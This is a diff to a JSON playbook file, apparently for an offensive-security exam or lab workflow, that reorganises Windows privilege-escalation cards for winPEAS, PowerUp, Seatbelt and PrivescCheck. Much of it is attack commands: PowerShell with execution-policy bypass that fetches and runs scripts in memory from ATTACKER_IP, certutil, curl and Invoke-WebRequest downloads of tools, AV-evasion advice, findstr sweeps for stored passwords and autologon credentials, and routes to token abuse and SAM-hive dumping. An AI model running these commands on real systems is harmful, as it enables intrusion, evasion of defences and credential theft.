@@ -16659,8 +16659,8 @@
  {
   "id": "v3-sa-37",
   "phase": "Standalone: Windows Privilege Escalation",
-  "title": "Run WinPEAS / PowerUp / Seatbelt",
-  "description": "Automated enumeration for Windows. WinPEAS is the most comprehensive. Everything stages in your own %TEMP% and every on-box line is cmd /c wrapped, so one copy-paste works in evil-winrm, a cmd rev shell and RDP. Focus on colored/highlighted findings.",
+  "title": "Run winPEAS — Windows privesc enumeration",
+  "description": "The most comprehensive Windows enumerator. Everything stages in %TEMP% so one copy-paste works in evil-winrm, a cmd rev shell and RDP. The read step below ranks the output into the exploit cards.",
   "commands": [
    {
     "cmd": "",
@@ -16717,7 +16717,7 @@
    }
   ],
   "kind": "check",
-  "objective": "Let an automated enumerator surface the privesc vectors on this host before you start reading them by hand.",
+  "objective": "Let winPEAS surface the Windows privesc vectors on this host before you start reading them by hand. Stage in your own %TEMP%, every on-box line cmd /c wrapped. PowerUp and Seatbelt are on the next card.",
   "env": "windows",
   "prereqs": [
    {
@@ -16852,22 +16852,6 @@
     "useWhen": "AV ate the file and you are on evil-winrm"
    },
    {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks\"",
-    "explanation": "Same, launched from cmd: powershell -ep bypass -c",
-    "section": "CHECK",
-    "route": "cmd (rev shell)",
-    "fallback": true,
-    "useWhen": "wp.exe MISSING / blocked by AV - run PowerUp in memory (no disk)"
-   },
-   {
-    "cmd": "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks",
-    "explanation": "PowerUp in memory - nothing on disk, hits every service/autorun/unquoted-path check in one shot",
-    "section": "CHECK",
-    "route": "PowerShell (evil-winrm)",
-    "fallback": true,
-    "useWhen": "wp.exe MISSING / blocked by AV - run PowerUp in memory (no disk)"
-   },
-   {
     "cmd": "cmd /c \"%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1\"",
     "explanation": "Full run into wp.txt (5-10 min). The same line works in evil-winrm, a cmd shell and RDP",
     "section": "RUN"
@@ -16917,125 +16901,154 @@
     "explanation": "Read the capture with peasread and route each finding to its card",
     "links": [
      [
-      "v4-wpe-read",
-      "Reading winPEAS / PowerUp / Seatbelt"
+      "v3-sa-37b",
+      "PowerUp & Seatbelt"
      ]
     ],
     "section": "READ"
    },
    {
+    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeAssignPrimary\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"SeDebug\\\" /c:\\\"SeLoadDriver\\\"\"",
+    "explanation": "Token privileges first - the fastest wins. SeImpersonate / SeAssignPrimary -> Potatoes. SeBackup / SeRestore -> SeBackup exploitation. SeDebug -> LSASS. SeLoadDriver -> driver card",
+    "section": "READ",
+    "fallback": true,
+    "useWhen": "you want the raw findstr instead of peasread"
+   },
+   {
+    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"AlwaysInstallElevated\\\" /c:\\\"Unquoted\\\" /c:\\\"Modifiable Services\\\" /c:\\\"File Permissions\\\"\"",
+    "explanation": "Misconfigurations: AlwaysInstallElevated (only real if BOTH hives == 1), unquoted service path with a writable dir, modifiable service binary or config",
+    "section": "READ",
+    "fallback": true,
+    "useWhen": "you want the raw findstr instead of peasread"
+   },
+   {
+    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"password\\\" /c:\\\"cmdkey\\\" /c:\\\"DefaultPassword\\\" /c:\\\"autologon\\\" /c:\\\"PSReadline\\\"\"",
+    "explanation": "Credentials: autologon, Credential Manager, PowerShell history, config files. A credential beats an exploit - quieter and it usually reuses",
+    "section": "READ",
+    "fallback": true,
+    "useWhen": "you want the raw findstr instead of peasread"
+   },
+   {
+    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"127.0.0.1\\\" /c:\\\"0.0.0.0\\\" /c:\\\"Scheduled\\\" /c:\\\"Installed\\\"\"",
+    "explanation": "Internal listeners (localhost-only services your scan never saw), scheduled tasks and installed software",
+    "section": "READ",
+    "fallback": true,
+    "useWhen": "anything in the first three passes was worth following up"
+   },
+   {
     "cmd": "",
     "step": true,
-    "explanation": "Optional: Seatbelt is extra context - saved credentials, RDP/PuTTY sessions, token privileges winPEAS tends to miss. Expand the fallbacks below for the full transfer/run/read chain.",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)"
+    "section": "READ",
+    "explanation": "SeImpersonate / SeAssignPrimary -> Potatoes (PrintSpoofer / GodPotato). The direct SYSTEM path if your user holds it.",
+    "links": [
+     [
+      "v3-sa-39",
+      "Token & privilege abuse (Potatoes)"
+     ]
+    ]
    },
    {
-    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\Seatbelt.exe %TEMP%\\sb.exe\"",
-    "explanation": "RDP: Seatbelt from the shared drive into your own Temp",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "route": "RDP",
-    "fallback": true,
-    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
+    "cmd": "",
+    "step": true,
+    "section": "READ",
+    "explanation": "SeBackup / SeRestore -> SeBackupPrivilege exploitation: save the SAM and SYSTEM hives, dump with secretsdump.",
+    "links": [
+     [
+      "v3-wpe-1",
+      "SeBackupPrivilege exploitation"
+     ]
+    ]
    },
    {
-    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe %TEMP%\\sb.exe\"",
-    "explanation": "HTTP from Kali when the share is not there",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "route": "RDP",
-    "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+    "cmd": "",
+    "step": true,
+    "section": "READ",
+    "explanation": "AlwaysInstallElevated (ONLY if both hives == 1), unquoted service path, modifiable service binary -> the privesc card for that class.",
+    "links": [
+     [
+      "v3-sa-42",
+      "AlwaysInstallElevated"
+     ],
+     [
+      "v3-wpe-10",
+      "Unquoted service path"
+     ],
+     [
+      "v3-sa-38",
+      "Service misconfigurations"
+     ]
+    ]
    },
    {
-    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe %TEMP%\\sb.exe\"",
-    "explanation": "Seatbelt over HTTP into %TEMP% - the one folder every logged-in user can write",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "route": [
-     "cmd (rev shell)",
-     "PowerShell (evil-winrm)"
-    ],
-    "fallback": true,
-    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
+    "cmd": "",
+    "step": true,
+    "section": "READ",
+    "explanation": "Scheduled task you can write, or an autorun under HKLM/HKCU Run -> their cards.",
+    "links": [
+     [
+      "v3-sa-40",
+      "Scheduled tasks & startup programs"
+     ],
+     [
+      "v3-wpe-11",
+      "Registry autorun"
+     ]
+    ]
    },
    {
-    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/Seatbelt.exe -o %TEMP%\\sb.exe\"",
-    "explanation": "curl.exe ships with Windows 10 1803+ / Server 2019+",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "route": [
-     "cmd (rev shell)",
-     "PowerShell (evil-winrm)"
-    ],
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file"
+    "cmd": "",
+    "step": true,
+    "section": "READ",
+    "explanation": "Credentials (cmdkey, autologon, PowerShell history, config files) -> Password hunting on Windows.",
+    "links": [
+     [
+      "v3-sa-41",
+      "Password hunting on Windows"
+     ]
+    ]
    },
    {
-    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile %TEMP%\\sb.exe\"",
-    "explanation": "Invoke-WebRequest, launched from cmd so %TEMP% still expands",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "route": [
-     "cmd (rev shell)",
-     "PowerShell (evil-winrm)"
-    ],
-    "fallback": true,
-    "useWhen": "curl is missing too (older than Windows 10)"
+    "cmd": "",
+    "step": true,
+    "section": "READ",
+    "explanation": "Internal listener on 127.0.0.1 your scan never saw -> Internal services & port forwarding.",
+    "links": [
+     [
+      "v3-sa-42d",
+      "Internal services & port forwarding"
+     ]
+    ]
    },
    {
-    "cmd": "upload /home/mark/evil/Seatbelt.exe C:/Users/<USER>/AppData/Local/Temp/sb.exe",
-    "explanation": "evil-winrm carries the file over WinRM - no HTTP needed. Path = what FOLDER printed, with forward slashes",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "route": "PowerShell (evil-winrm)",
-    "fallback": true,
-    "useWhen": "the box cannot reach Kali on 8081 (egress filtered)"
+    "cmd": "",
+    "step": true,
+    "section": "READ",
+    "explanation": "Old build and few hotfixes -> Windows kernel exploits (last resort; a wrong kernel exploit costs a revert).",
+    "links": [
+     [
+      "v3-sa-42c",
+      "Windows kernel exploits"
+     ]
+    ]
    },
    {
-    "cmd": "cmd /c \"if exist %TEMP%\\sb.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "Seatbelt is there? MISSING right after a download that reported success = AV deleted it",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "fallback": true,
-    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
-   },
-   {
-    "cmd": "cmd /c \"%TEMP%\\sb.exe -group=user > %TEMP%\\sb.txt 2>&1\"",
-    "explanation": "User-focused checks into sb.txt",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "fallback": true,
-    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
-   },
-   {
-    "cmd": "cmd /c \"%TEMP%\\sb.exe -group=all > %TEMP%\\sb.txt 2>&1\"",
-    "explanation": "Every check",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "fallback": true,
-    "useWhen": "-group=user found nothing and you want every check (thorough but noisy)"
-   },
-   {
-    "cmd": "cmd /c \"type %TEMP%\\sb.txt\"",
-    "explanation": "Read the Seatbelt result",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "fallback": true,
-    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
-   },
-   {
-    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sb.txt sb.txt",
-    "explanation": "Pull it back over evil-winrm (path from FOLDER, forward slashes)",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "route": "PowerShell (evil-winrm)",
-    "fallback": true,
-    "useWhen": "you want the file on Kali"
-   },
-   {
-    "cmd": "cmd /c \"copy %TEMP%\\sb.txt \\\\tsclient\\evil\\sb.txt\"",
-    "explanation": "RDP: copy to ~/evil",
-    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
-    "route": "RDP",
-    "fallback": true,
-    "useWhen": "you want the file on Kali"
+    "cmd": "",
+    "step": true,
+    "section": "READ",
+    "explanation": "Nothing jumped out on winPEAS? Try the PowerUp and Seatbelt card next. PowerUp AbuseFunction lines are often the direct fix; Seatbelt surfaces saved creds and RDP/PuTTY sessions winPEAS misses.",
+    "links": [
+     [
+      "v3-sa-37b",
+      "PowerUp & Seatbelt — supplementary enumeration"
+     ]
+    ]
    }
   ],
   "seeAlso": [
    {
-    "id": "v4-wpe-read",
-    "title": "Reading winPEAS / PowerUp / Seatbelt — what each finding means and where to go",
-    "why": "the output, section by section, routed to its card"
+    "id": "v3-sa-37b",
+    "title": "PowerUp & Seatbelt — supplementary enumeration",
+    "why": "When winPEAS turns up nothing, try these"
    }
   ],
   "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
@@ -17050,105 +17063,59 @@
   "priority": 9
  },
  {
-  "id": "v4-wpe-read",
+  "id": "v3-sa-37b",
   "phase": "Standalone: Windows Privilege Escalation",
+  "priority": 10,
   "kind": "check",
   "env": "windows",
   "workflow": true,
-  "title": "Reading winPEAS / PowerUp / Seatbelt — what each finding means and where to go",
-  "description": "Two thousand lines of colour at hour five. Red is a confirmed misconfiguration, yellow is worth a look, green is information. Read the sections in this order; each line here names the card that exploits it. Mind the false friends at the end. Quicker on Kali: copy wp.txt back and run peasread wp.txt, which does this read for you.",
-  "objective": "Turn a winPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
+  "title": "PowerUp & Seatbelt — supplementary enumeration",
+  "objective": "When winPEAS turns up nothing or is blocked: PowerUp flags service/path/autologon misconfigs in memory (no disk); Seatbelt surfaces saved credentials, RDP/PuTTY sessions and token privileges winPEAS tends to miss.",
+  "description": "Second-pass Windows enumeration. PowerUp is in memory so AV rarely catches it. Seatbelt is an exe - stage it like winPEAS. Each finding routes to the card that exploits it.",
+  "pickerLabel": "I am on the box via",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ],
   "commands": [
    {
-    "cmd": "peasread wp.txt",
-    "explanation": "After evil-winrm download C:\\Windows\\Temp\\wp.txt wp.txt: CHECK THESE FIRST ranks the Windows leads with the card each one belongs to. The findstr lines below are the on-target fallback",
-    "env": "kali"
-   },
-   {
-    "cmd": "findstr /i /c:\"SeImpersonate\" /c:\"SeAssignPrimary\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"SeDebug\" /c:\"SeLoadDriver\" C:\\Windows\\Temp\\wp.txt",
-    "explanation": "Token privileges first - the fastest wins on the exam. SeImpersonate or SeAssignPrimary: Potatoes. SeBackup/SeRestore: the hives card. SeDebug: LSASS. SeLoadDriver: the driver card"
-   },
-   {
-    "cmd": "findstr /i /c:\"AlwaysInstallElevated\" /c:\"Unquoted\" /c:\"Modifiable Services\" /c:\"File Permissions\" /c:\"Folder Permissions\" C:\\Windows\\Temp\\wp.txt",
-    "explanation": "Misconfigurations: AlwaysInstallElevated (only real when BOTH hives say 1), an unquoted service path with a writable directory on it, a service whose binary or config you can modify"
-   },
-   {
-    "cmd": "findstr /i /c:\"password\" /c:\"cmdkey\" /c:\"DefaultPassword\" /c:\"autologon\" /c:\"PSReadline\" /c:\"Credentials\" C:\\Windows\\Temp\\wp.txt",
-    "explanation": "Credentials: autologon, Credential Manager, PowerShell history and transcripts, config files. A credential beats an exploit - it is quieter and it usually reuses"
+    "cmd": "",
+    "step": true,
+    "explanation": "Run winPEAS first (card 9). Come here when it was empty, blocked by AV, or you want PowerUp AbuseFunction lines or Seatbelt saved-credential sweep.",
+    "links": [
+     [
+      "v3-sa-37",
+      "Run winPEAS"
+     ]
+    ]
    }
   ],
   "alternatives": [
    {
-    "cmd": "peasread wp.txt --top 50 && xdg-open wp.html",
-    "explanation": "With the fifty strongest red lines and the offline HTML report",
-    "env": "kali"
+    "cmd": "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks",
+    "explanation": "PowerUp in memory - nothing on disk, hits every service / unquoted-path / autorun / autologon check in one shot",
+    "section": "POWERUP (IN MEMORY)",
+    "route": "PowerShell (evil-winrm)"
    },
    {
-    "cmd": "findstr /i /c:\"127.0.0.1\" /c:\"0.0.0.0\" /c:\"Scheduled\" /c:\"Installed\" C:\\Windows\\Temp\\wp.txt",
-    "explanation": "On the target: internal listeners, scheduled tasks and installed software from the raw capture"
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks\"",
+    "explanation": "Same, launched from cmd",
+    "section": "POWERUP (IN MEMORY)",
+    "route": "cmd (rev shell)"
    },
    {
-    "cmd": "",
-    "step": true,
-    "explanation": "SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege -> whoami /priv, the Spooler check and the potato choice are on Token & privilege abuse",
-    "links": [
-     [
-      "v3-sa-39",
-      "Token & privilege abuse (Potatoes)"
-     ]
-    ]
-   },
-   {
-    "cmd": "whoami /priv | findstr /i \"SeBackup SeRestore\"",
-    "explanation": "SeBackupPrivilege -> SeBackupPrivilege exploitation (save the hives, secretsdump them). SeRestore is on the same card",
-    "env": "windows"
-   },
-   {
-    "cmd": "cmd /c \"reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated & reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\"",
-    "explanation": "AlwaysInstallElevated -> its card, only if both keys are 1. winPEAS flags it when one is set, which is the commonest false friend. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
-    "env": "windows"
-   },
-   {
-    "cmd": "wmic service get name,pathname,startmode | findstr /i /v \"C:\\Windows\\\\\" | findstr /i /v \"\\\"\"",
-    "explanation": "Unquoted service path -> Unquoted service path exploitation. Only matters if a directory on the path is writable and the service restarts or runs as SYSTEM; winPEAS lists both conditions, read both",
-    "env": "windows"
-   },
-   {
-    "cmd": "icacls \"C:\\Program Files\\<APP>\\service.exe\"",
-    "explanation": "Modifiable service binary or its folder -> Service misconfigurations. (F) or (M) for your user or Users, not Administrators, is the one that counts",
-    "env": "windows"
-   },
-   {
-    "cmd": "schtasks /query /fo LIST /v | findstr /i /c:\"Task To Run\" /c:\"Run As User\"",
-    "explanation": "Scheduled task running as SYSTEM with a script or binary you can write -> Scheduled tasks & startup programs",
-    "env": "windows"
-   },
-   {
-    "env": "windows",
-    "cmd": "",
-    "step": true,
-    "explanation": "Saved credentials (cmdkey) and the autologon password in Winlogon: both lines live on the Password hunting card",
-    "links": [
-     [
-      "v3-sa-41",
-      "Password hunting on Windows"
-     ]
-    ]
-   },
-   {
-    "cmd": "netstat -ano | findstr LISTENING | findstr 127.0.0.1",
-    "explanation": "A service bound to localhost that the scan never saw -> Internal services & port forwarding. Databases and admin consoles live here",
-    "env": "windows"
-   },
-   {
-    "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"Hotfix\"",
-    "explanation": "Old build and few hotfixes -> Windows kernel exploits, last resort. The false friend: winPEAS lists CVEs by build without checking the patch, and a wrong kernel exploit costs a revert",
-    "env": "windows"
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended\"",
+    "explanation": "PrivescCheck -Extended - another in-memory enumerator, a good alternative when PowerUp is caught",
+    "section": "POWERUP (IN MEMORY)",
+    "fallback": true,
+    "useWhen": "PowerUp is flagged too"
    },
    {
     "cmd": "",
     "step": true,
-    "explanation": "PowerUp: every finding prints an AbuseFunction line - that is the exact command that fixes it in your favour. Services, unquoted paths and AlwaysInstallElevated go to their cards",
+    "section": "READ POWERUP",
+    "explanation": "Every PowerUp finding prints an AbuseFunction line - that is literally the one-liner that exploits it. Services, unquoted paths and AlwaysInstallElevated each route to their dedicated card.",
     "links": [
      [
       "v3-sa-38",
@@ -17167,7 +17134,111 @@
    {
     "cmd": "",
     "step": true,
-    "explanation": "Seatbelt: context, not a direct privesc. Saved creds, RDP/PuTTY sessions and interesting files go to Password hunting; token privileges go to Potatoes",
+    "section": "READ POWERUP",
+    "explanation": "AutoLogon credentials: PowerUp prints the plaintext DefaultPassword if the Winlogon hive has it - this is often a domain credential.",
+    "links": [
+     [
+      "v3-sa-41",
+      "Password hunting on Windows"
+     ]
+    ]
+   },
+   {
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\Seatbelt.exe %TEMP%\\sb.exe\"",
+    "explanation": "RDP: Seatbelt from the shared drive into your own Temp",
+    "section": "SEATBELT — TRANSFER",
+    "route": "RDP"
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe %TEMP%\\sb.exe\"",
+    "explanation": "HTTP from Kali when the share is not there",
+    "section": "SEATBELT — TRANSFER",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirect was refused"
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe %TEMP%\\sb.exe\"",
+    "explanation": "Seatbelt over HTTP into %TEMP% - the one folder every user can write",
+    "section": "SEATBELT — TRANSFER",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ]
+   },
+   {
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/Seatbelt.exe -o %TEMP%\\sb.exe\"",
+    "explanation": "curl.exe ships with Windows 10 1803+ / Server 2019+",
+    "section": "SEATBELT — TRANSFER",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender ate it"
+   },
+   {
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile %TEMP%\\sb.exe\"",
+    "explanation": "Invoke-WebRequest, launched from cmd so %TEMP% still expands to the box user",
+    "section": "SEATBELT — TRANSFER",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "fallback": true,
+    "useWhen": "curl is missing too (older than Windows 10 1803)"
+   },
+   {
+    "cmd": "upload /home/mark/evil/Seatbelt.exe C:/Users/<USER>/AppData/Local/Temp/sb.exe",
+    "explanation": "evil-winrm carries the file over WinRM - no HTTP needed",
+    "section": "SEATBELT — TRANSFER",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "the box cannot reach Kali on 8081"
+   },
+   {
+    "cmd": "cmd /c \"if exist %TEMP%\\sb.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "Seatbelt is there? MISSING right after a download means Defender ate it",
+    "section": "SEATBELT — TRANSFER"
+   },
+   {
+    "cmd": "cmd /c \"%TEMP%\\sb.exe -group=user > %TEMP%\\sb.txt 2>&1\"",
+    "explanation": "User-focused checks into sb.txt - saved creds, RDP/PuTTY sessions, interesting files, token details",
+    "section": "SEATBELT — RUN"
+   },
+   {
+    "cmd": "cmd /c \"%TEMP%\\sb.exe -group=all > %TEMP%\\sb.txt 2>&1\"",
+    "explanation": "Every Seatbelt check - thorough but noisy",
+    "section": "SEATBELT — RUN",
+    "fallback": true,
+    "useWhen": "-group=user found nothing and you still believe this host has something"
+   },
+   {
+    "cmd": "cmd /c \"type %TEMP%\\sb.txt\"",
+    "explanation": "Read the Seatbelt capture on the box",
+    "section": "SEATBELT — READ"
+   },
+   {
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sb.txt sb.txt",
+    "explanation": "evil-winrm: pull the capture back to Kali - forward slashes (strips backslashes). Saves to the folder you launched evil-winrm from",
+    "section": "SEATBELT — READ",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "you want the file on Kali"
+   },
+   {
+    "cmd": "cmd /c \"copy %TEMP%\\sb.txt \\\\tsclient\\evil\\sb.txt\"",
+    "explanation": "RDP: copy to ~/evil through the shared drive",
+    "section": "SEATBELT — READ",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "you want the file on Kali"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "SEATBELT — READ",
+    "explanation": "Saved creds, RDP/PuTTY sessions, config files -> Password hunting. Token privileges (SeImpersonate etc) -> Potatoes.",
     "links": [
      [
       "v3-sa-41",
@@ -17180,98 +17251,65 @@
     ]
    }
   ],
-  "expected": "Each findstr prints the matching lines with the section header above them, or nothing. Nothing from the first three commands and this box escalates through position (a localhost service, a task) or a kernel - or not at all, and the credential route from another host is the way.",
-  "interpretation": "Read in the order of the primaries: privileges, then misconfigurations, then credentials, then position. Stop at the first red line with a card and work that card; winPEAS keeps running leads below it that are slower or weaker.\n\nFalse friends, in the order they waste time: AlwaysInstallElevated set in one hive only; folders writable by Administrators that winPEAS colours as writable; the long CVE list under the build number, which ignores installed patches; Credential Guard and LAPS lines on a standalone that mean nothing; every green line.\n\nA credential line outranks every exploit line: a password in a config file is quieter, surer, and usually opens another host too.",
+  "expected": "PowerUp returns AbuseFunction lines for each finding. Seatbelt -group=user prints saved creds, sessions and token privileges. On a clean host both can print \"nothing of interest\" - that is a real answer.",
+  "interpretation": "PowerUp AbuseFunction lines are literal one-liners that exploit the finding - run them in the same PowerShell session. Seatbelt is CONTEXT (what user data is on the box), not direct privesc - every finding routes to Password hunting or Potatoes. AutoLogon surfacing a plaintext DefaultPassword is often a domain cred and is the single most valuable thing either tool returns.",
   "decision": [
    {
     "set": "done_find",
-    "when": "A privilege line - go to the Potatoes card, or the SeBackup card. Record it in Evidence first.",
-    "next": "v3-sa-39"
-   },
-   {
-    "set": "done_find",
-    "when": "A service, path or task you can modify - record it in Evidence and go to the service misconfiguration card.",
-    "next": "v3-sa-38"
-   },
-   {
-    "set": "done_find",
-    "when": "A credential line - record it in Evidence and go to password hunting to confirm it, then spray it.",
-    "next": "v3-sa-41"
+    "when": "PowerUp returned an AbuseFunction, or Seatbelt turned up a saved cred / autologon / SeImpersonate: go to the card for the finding and screenshot the Evidence line (AbuseFunction, cmdkey entry or SeImpersonate privilege)"
    },
    {
     "set": "done_none",
-    "when": "Every section read, nothing red with a card - COMPLETE; try the kernel card last, or escalate through another host's credential.",
-    "next": "v3-sa-42c"
-   },
-   {
-    "set": "review",
-    "when": "Red lines you cannot place - check the false-friends list above, then the situational-awareness card, before chasing them."
-   },
-   {
-    "set": "working",
-    "when": "Still reading. Stay on this until every red line has a card or a reason."
+    "when": "Both tools ran, the output was read and nothing is actionable: move on to Windows kernel exploits (last resort) or the next host"
    },
    {
     "set": "blocked",
-    "when": "The tool never finished or was killed by AV - fall back to the situational-awareness card and the manual checks. Note what is missing, and come back when you have it."
+    "when": "Both tools are caught by AV and the in-memory IEX also fails: fall back and read the on-target winPEAS findstr output instead"
    }
   ],
   "seeAlso": [
    {
     "id": "v3-sa-37",
-    "title": "Run WinPEAS / PowerUp / Seatbelt",
-    "why": "producing the file this card reads"
+    "title": "Run winPEAS",
+    "why": "Run winPEAS first; this card is the second pass"
    },
    {
     "id": "v3-sa-39",
     "title": "Token & privilege abuse (Potatoes)",
-    "why": "SeImpersonate"
-   },
-   {
-    "id": "v3-wpe-1",
-    "title": "SeBackupPrivilege exploitation",
-    "why": "SeBackup / SeRestore"
-   },
-   {
-    "id": "v3-sa-38",
-    "title": "Service misconfigurations",
-    "why": "modifiable services"
-   },
-   {
-    "id": "v3-wpe-10",
-    "title": "Unquoted service path exploitation",
-    "why": "unquoted paths"
-   },
-   {
-    "id": "v3-sa-42",
-    "title": "AlwaysInstallElevated & UAC bypass",
-    "why": "both hives set"
-   },
-   {
-    "id": "v3-sa-40",
-    "title": "Scheduled tasks & startup programs",
-    "why": "writable task targets"
+    "why": "SeImpersonate finding goes here"
    },
    {
     "id": "v3-sa-41",
     "title": "Password hunting on Windows",
-    "why": "credential lines"
+    "why": "Seatbelt saved creds / autologon go here"
    },
    {
-    "id": "v3-sa-42d",
-    "title": "Internal services & port forwarding (Windows)",
-    "why": "localhost listeners"
+    "id": "v3-sa-38",
+    "title": "Service misconfigurations",
+    "why": "PowerUp AbuseFunction for services"
    },
    {
-    "id": "v3-sa-42c",
-    "title": "Windows kernel exploits",
-    "why": "last resort"
+    "id": "v3-wpe-10",
+    "title": "Unquoted service path",
+    "why": "PowerUp AbuseFunction for unquoted paths"
+   },
+   {
+    "id": "v3-sa-42",
+    "title": "AlwaysInstallElevated",
+    "why": "PowerUp finding (only if both hives == 1)"
    }
   ],
-  "tools": [],
-  "links": [],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
-  "priority": 10
+  "install": [
+   "PowerUp.ps1",
+   "Seatbelt.exe",
+   "PrivescCheck.ps1"
+  ],
+  "tools": [
+   "PowerUp",
+   "Seatbelt",
+   "PrivescCheck"
+  ],
+  "links": []
  },
  {
   "id": "v3-sa-42d",
